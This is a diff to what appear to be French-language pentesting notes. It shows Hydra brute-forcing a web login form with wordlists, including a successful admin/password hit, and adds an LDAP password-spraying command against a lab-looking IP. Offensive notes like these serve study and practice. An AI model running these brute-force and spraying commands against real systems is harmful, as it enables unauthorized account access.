@@ -25,3 +25,10 @@ $ hydra -L /usr/share/seclists/Fuzzing/login_bypass.txt -P /usr/share/seclists/F
 [80][http-post-form] host: {target_ip}   login: admin   password: password
 [STATUS] 3761.00 tries/min, 3761 tries in 00:01h, 690128 to do in 03:04h, 16 active
 ```
+
+### Windows test login ldap
+
+avec un fichier user.txt et le pass `BabyStart123!`
+```shell
+hydra -L user.txt -p 'BabyStart123!' ldap3://10.129.234.71 -t 1 -V
+```
